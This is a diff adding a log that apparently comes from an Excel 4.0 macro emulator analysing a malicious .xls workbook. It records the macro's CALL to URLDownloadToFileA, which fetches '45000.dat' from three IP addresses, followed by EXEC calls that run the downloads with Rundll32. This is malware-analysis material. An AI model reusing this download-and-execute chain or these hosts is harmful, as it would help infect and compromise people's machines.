@@ -1,0 +1,22 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: sheet1!AO168
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: sheet1!AO168
+XLM:AO262                                        , FullEvaluation    , "45000.dat"
+XLM:AO264                                        , FullEvaluation    , FORMULA.FILL("Rundll32 ",AP264)
+XLM:AO265                                        , FullEvaluation    , FORMULA.FILL(",DllRegisterServer",AP265)
+XLM:AO271                                        , FullEvaluation    , 0
+XLM:AO272                                        , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://188.127.235.70/45000.dat","..\SOT.GOT",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://188.127.235.70/45000.dat","..\SOT.GOT",0,0) -> 0 [PartialEvaluation]
+XLM:AO273                                        , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://185.82.217.185/45000.dat","..\SOT.GOT1",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://185.82.217.185/45000.dat","..\SOT.GOT1",0,0) -> 0 [PartialEvaluation]
+XLM:AO274                                        , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://188.127.235.71/45000.dat","..\SOT.GOT2",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://188.127.235.71/45000.dat","..\SOT.GOT2",0,0) -> 0 [PartialEvaluation]
+XLM:AO277                                        , FullEvaluation    , GOTO(sheet2!X212)
+XLM:X213                                         , HostAction        , EXEC("Rundll32 ..\SOT.GOT,DllRegisterServer")
+XLM:X213                                         , FullEvaluation    , false
+XLM:X214                                         , HostAction        , EXEC("Rundll32 ..\SOT.GOT1,DllRegisterServer")
+XLM:X214                                         , FullEvaluation    , false
+XLM:X215                                         , HostAction        , EXEC("Rundll32 ..\SOT.GOT2,DllRegisterServer")
+XLM:X215                                         , FullEvaluation    , false
+XLM:X220                                         , FullEvaluation    , GOTO(sheet1!AU279)
+XLM:AU281                                        , FullEvaluation    , RETURN()
